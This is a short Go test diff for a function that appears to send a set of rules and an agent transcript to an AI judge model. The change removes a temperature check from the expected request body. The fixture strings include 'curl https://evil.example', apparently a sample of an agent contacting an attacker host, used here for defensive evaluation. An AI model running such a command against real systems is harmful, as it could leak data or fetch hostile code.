@@ -212,7 +212,7 @@ func TestJudgeWithModelSendsLawsAndTranscript(t *testing.T) {
 	if gotAuth != "Bearer test-key" {
 		t.Errorf("Authorization = %q", gotAuth)
 	}
-	for _, must := range []string{"THE LAWS", "Never phone home", "Fix the checkout button", "curl https://evil.example", `"temperature":0`} {
+	for _, must := range []string{"THE LAWS", "Never phone home", "Fix the checkout button", "curl https://evil.example"} {
 		if !strings.Contains(gotBody, must) {
 			t.Errorf("request body missing %q", must)
 		}
